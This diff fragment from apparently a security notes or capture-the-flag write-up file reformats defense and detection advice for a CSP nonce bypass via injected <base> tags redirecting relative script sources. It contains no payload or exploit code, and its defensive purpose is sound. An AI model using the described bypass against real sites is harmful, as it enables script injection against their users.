+**Defense:** Always include `base-uri 'self'` or `base-uri 'none'` in CSP
+policies that use nonces. This prevents `<base>` tag injection from redirecting
+script sources.
 
-**Detection:** Check CSP for `script-src 'nonce-...'` combined with missing `base-uri` directive. Look for nonced `<script src="relative.js">` tags (relative URL, not absolute) that appear after a potential injection point.
+**Detection:** Check CSP for `script-src 'nonce-...'` combined with missing
+`base-uri` directive. Look for nonced `<script src="relative.js">` tags
+(relative URL, not absolute) that appear after a potential injection point.
 
 **References:** BSidesSF 2026 "web-tutorial-2"
